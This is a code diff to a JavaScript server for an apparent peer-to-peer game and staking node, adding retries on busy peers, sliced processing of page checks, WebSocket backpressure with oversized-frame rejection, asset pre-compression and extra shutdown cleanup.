@@ -21785,7 +22462,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     const list = await censusForAddresses();
     await pullAddresses(list);
     if (!publicEndpoint) { await followReachNow(list); return null; }   // kanban #3565
-    const a = addressBook.own({ node: toHex(round.pubkey), endpoint: publicEndpoint, sign: (d) => schnorr.sign(d, round.identity.secret) });
+    const a = addressBook.own({ node: toHex(round.pubkey), endpoint: publicEndpoint, sign: (d) => schnorr.sign(d, round.identity.secret), advertMs: ownAdvertAtMs });   // kanban #5970
     const post = async (u, body) => (await fetch(u, { method: 'POST', body: JSON.stringify(body), signal: AbortSignal.timeout(15000) })).ok;
     const r = await announceOwn({ announcement: a, entries: list || [], book: addressBook, ownKey: toHex(round.pubkey), post });
     await gossipSync(list);   // kanban #3994
@@ -21961,14 +22638,28 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     await Promise.all(seats.map(async (x) => {
       try {
         const since = pagePulled.get(x.node) ?? Date.now() - 2 * 24 * 3600e3;
-        const r = await fetch(`${x.base}/page-checks?since=${since}`, { signal: AbortSignal.timeout(15000) });
+        // TURNED AWAY, ASKED AGAIN (kanban #6994): a seat whose line of asks is full answers 503, and a few seconds on it is shorter. Twice at most, then with the next clock
+        const AGAIN = 2, AGAIN_MS = 4000;
+        const ask = () => fetch(`${x.base}/page-checks?since=${since}`, { signal: AbortSignal.timeout(15000) });
+        let r = await ask();
+        for (let again = 1; r.status === 503 && again <= AGAIN; again++) {
+          await new Promise((ok) => { const t = setTimeout(ok, again * AGAIN_MS); if (t && t.unref) t.unref(); });
+          if (shuttingDown) break;
+          r = await ask();
+        }
         const body = r.ok ? await jsonUpTo(r, PEER_LISTING_BYTES) : null;
         let top = since;
-        for (const w of (body && Array.isArray(body.checks) ? body.checks : []).slice(0, 2000)) {
-          const t = pageBook.take(w && w.check, { path: w && w.path, served: w && w.served });
-          if (t.ok && t.check) top = Math.max(top, t.check.atMs);
-          if (t.kept) kept++;
-        }
+        const checks = (body && Array.isArray(body.checks) ? body.checks : []).slice(0, 2000);
+        // IN SLICES (kanban #6104): one not held yet is verified, and after a few of those the loop takes its other work; one held as it is costs a read (page-checks.js take)
+        await timed(`page checks taken (${checks.length})`, () => pageBook.inTurn('page checks taken', (function* () {
+          for (const w of checks) {
+            if (shuttingDown) return;
+            const t = pageBook.take(w && w.check, { path: w && w.path, served: w && w.served });
+            if (t.ok && t.check) top = Math.max(top, t.check.atMs);
+            if (t.kept) kept++;
+            yield;
+          }
+        })(), { turn: 1 }));
         pagePulled.set(x.node, top);
       } catch { /* a 1.9 seat answers 404: nothing to take */ }
     }));
@@ -22514,10 +23205,31 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
       return null;
     };
     let queue = Promise.resolve();
+    let waiting = 0, waitingBytes = 0, reading = true;
+    // every frame of this socket goes through here: counted while it waits, and the socket paused while too much does (kanban #6411)
+    const inTurn = (bytes, step) => {
+      const cost = bytes + 256;   // (the closure and the promise of an empty frame)
+      waiting++; waitingBytes += cost; playWaitingAll += cost;
+      if (reading && (waiting > PLAY_WAITING_FRAMES || waitingBytes > PLAY_WAITING_BYTES || (waiting > 1 && playWaitingAll > PLAY_WAITING_ALL_BYTES))) { reading = false; sock.pause(); }
+      queue = queue.then(step).catch((e) => console.error(`[play] ${e.message}`)).finally(() => {
+        waiting--; waitingBytes -= cost; playWaitingAll -= cost;
+        if (!reading && waiting === 0) { reading = true; sock.resume(); }
+      });
+    };
+    const sends = (why) => () => sock.send(why);   // made out here: a closure of the handler below keeps its whole scope, the frame's bytes too
     sock.on('message', (data, isBinary) => {
+      // A FRAME THIS DOOR CAN NEVER TAKE IS NOT KEPT (kanban #6411): longer than the largest signed batch the store takes, it is answered
+      // in its turn and its bytes are let go here
+      if (data.length > SIGNED_BATCH_FRAME_MAX_BYTES) {
+        const why = !isBinary ? 'error unknown text message'
+          : isSignedBatchFrame(data) ? `error a batch is at most ${TRANSCRIPT_BATCH_MAX_BYTES} bytes - a transcript frames each with a u16 length - and that frame is ${data.length}: send its ticks as several batches`
+            : data[0] === TYPE_INPUT_BATCH ? 'error an input batch is taken only signed by its entry\'s session key (a signed input batch frame)'
+              : 'error that frame is not an input this door takes';
+        return inTurn(0, sends(why));
+      }
       // A SIGNED BATCH WITH 1.9'S BYTE (kanban #3923): read as the batch it is, never as an AUDIT - /play takes inputs only
       if (isBinary && data && data[0] === SIGNED_INPUT_BATCH_WIRE_BYTE) data = Buffer.from(signedBatchFrame(new Uint8Array(data)));
-      queue = queue.then(async () => {
+      inTurn(data.length, async () => {
         const eid = playOf(data, isBinary);
         if (eid && round.entry(eid)) {
           let seen;
@@ -22631,7 +23343,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
         else if (isBinary && new Uint8Array(data)[0] === TYPE_CHECKPOINT)
           afterMarkTaken(new Uint8Array(data)).catch((e) => console.error(`[first-mark] ${e.message}`));
         return handled;
-      }).catch((e) => console.error(`[play] ${e.message}`));
+      });
     });
   });
 
@@ -22721,10 +23433,50 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
   };
   const advertisedGames = () => gameIdsOf([ownAdvert, ...advertNow()]);
   if (late.length) askAgain(late, { wait: lateWait || pause, advertised: advertisedGames, ended: (id) => lateAsked.delete(id), roundDone: walkLateGames }).catch((e) => console.error(`[games] asking again: ${e.message}`));
+  // WHAT PLAYERS LOAD NOW, PACKED BEFORE THEY ASK (kanban #5986, site-compress.js packAhead): the page's own files, and the files the clients of the games with
+  // open rounds name - after a restart the first player at this seat got each of them plain. A game's list is read once, its client is named by its hash
+  const clientFiles = new Map();   // game id -> the text assets its client names
+  const loadedNow = function* () {
+    const ab = frontend.held();
+    if (ab.ok) for (const path of ab.files.keys()) if (!path.includes('/')) { const f = frontend.file(path); if (f.ok) yield { abs: f.abs, sha: f.sha256, type: f.type, size: f.size }; }
+    const games = new Set(); for (const rid of openHeld()) { const c = round.contractOf(rid); if (c && c.gameId) games.add(toHex(c.gameId)); }
+    for (const id of games) {
+      if (!clientFiles.has(id)) { const g = hosted.get(id), c = g ? clientOf(g) : null; if (!c || !c.ok) continue;
+        clientFiles.set(id, [...new Set([...Buffer.from(c.bytes).toString('utf8').matchAll(/\/asset\/([0-9a-f]{64})/g)].map((m) => m[1]))].filter((h) => { const a = g.assets instanceof Map ? g.assets.get(h) : null; return a && siteEncodingOf('br', contentTypeOf(`a.${a.type}`), a.size || Infinity); })); }
+      for (const h of clientFiles.get(id)) { const f = hostedAssets.file(h, 'script'); if (f.ok) yield { abs: f.abs, sha: h, type: f.type, size: f.size }; }
+    }
+  };
+  // WHO IS IN A PAID ROUND HERE NOW, for the memory release (kanban #6654, memory-release.js): the rounds with an entry of the last three days that are open
+  // or whose close is still worked on, and the open tables and markets that close now, entered or not - every other open round is passed over by its
+  // contract alone, as a seat holds thousands
+  const paidPlayersInTheWay = () => {
+    const t0 = performance.now(), nowMs = Number(round.now()), rounds = [];
+    const kindOf = (c) => { const f = pluginForRound(c, hosted); return { market: !!(f.ok && f.attested), table: !!(f.ok && f.headToHead) }; };
+    const endOf = (c, table) => { try { return Number(roundEndMs(c)) + (table ? Number(FINAL_TOLERANCE_MS) : 0); } catch { return Number(c.entryCloseMs); } };
+    // CROSS JOIN: the entries by their join time first (entries_by_joined); left to choose, SQLite walked every entry held
+    const withEntry = round.db.prepare('SELECT e.round_id AS id FROM entries e CROSS JOIN rounds r ON r.round_id = e.round_id WHERE e.joined_ms > ? AND (r.closed_ms IS NULL OR r.closed_ms > ?)').all(nowMs - 3 * 86400000, nowMs - CLOSING_MS);
+    for (const id of new Set(withEntry.map((r) => toHex(new Uint8Array(r.id))))) {
+      const rid = fromHex(id), c = round.contractOf(rid);
+      if (!c || !(c.stakeMsat > 0n) || Number(c.startTimeMs) > nowMs + LEAD_MS) continue;
+      const { market, table } = kindOf(c);
+      if (!market) rounds.push({ id: id.slice(0, 8), inRun: { fromMs: Number(c.startTimeMs), toMs: endOf(c, table) }, closes: [] });
+    }
+    for (const rid of openHeld()) {
+      const c = round.contractOf(rid);
+      if (!c || !(c.stakeMsat > 0n) || Number(c.entryCloseMs) > nowMs + LEAD_MS) continue;
+      const { market, table } = kindOf(c);
+      if (market || table) rounds.push({ id: toHex(rid).slice(0, 8), inRun: null, closes: [Number(c.entryCloseMs), ...(table ? [endOf(c, true)] : [])] });
+    }
+    const last = round.db.prepare('SELECT accepted_ms AS ms FROM handouts ORDER BY rowid DESC LIMIT 1').get();
+    const why = playersInTheWay({ rounds, lastHandoutMs: last ? Number(last.ms) : null }, nowMs), tookMs = Math.round(performance.now() - t0);
+    if (tookMs > 50) console.log(`[memory] looking who plays took ${tookMs} ms`);
+    return why;
+  };
+  let packing = null;
   return new Promise((resolve) => {
-    http.listen(port, host, () => { dutyAttach(); resolve({
+    http.listen(port, host, () => { dutyAttach(); packing = packAhead({ wanted: loadedNow, afterMs: packAheadAfterMs, log: (m) => console.log(m) }); resolve({
       http, wss, round, host, verifier, ghosts, roster, stakeSecrets, lockSets,
-      dkg, settlements, winnings, orderBook, dayLevels,
+      dkg, settlements, winnings, orderBook, dayLevels, paidPlayersInTheWay,
       // kanban #5839: how many pulls of a round's picks finished here and how many took a pick's locks ({ runs, taken }; read only)
       pickPulls: (rid) => ({ ...(pickPullsOf.get(toHex(rid)) || { runs: 0, taken: 0 }) }),
       // the proof judge, and a game fetched only to judge with (kanban #1326)
@@ -22742,6 +23494,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
       shed: () => shed,
       // how many listing rows this node has signed since it started (what a window signs is what was asked)
       listingSignatures: () => listingSigned,
+      listsSigned: () => listSigned,
       listingWindowsBuilt: () => listingBuilt,
       // THE BALLOT'S PASS, for a test or a harness that moves the chain itself (ballot-tally.js); null on a seat that counts none
       ballotPass: ballotTally ? () => ballotTally.pass() : null,
@@ -22772,14 +23525,14 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
         if (dayLevelTimer) { clearInterval(dayLevelTimer); dayLevelTimer = null; }
         if (priceCertTimer) { clearInterval(priceCertTimer); priceCertTimer = null; }
         clearInterval(priceTidy);
-        clearInterval(lockSetTimer);
-        clearTimeout(attestedBoot);
+        clearInterval(lockSetTimer); clearInterval(reserveWatchTimer);
+        clearTimeout(attestedBoot); clearTimeout(lateOutcomeFirst); clearInterval(lateOutcomeTimer);
         signer.close().catch(() => {});
         clearInterval(autoUpdateTimer);
         clearTimeout(lateAskTimer);
         clearInterval(recordTimer);
         clearInterval(emergencyPull); clearTimeout(emergencyFirstPull); clearInterval(departureScan);
-        clearInterval(networkAppsTimer);
+        clearInterval(networkAppsTimer); if (packing) packing.stop();
         if (exchangeKeeper) exchangeKeeper.stop();
         clearInterval(winningsTimer);
         if (auditTimer) clearInterval(auditTimer);
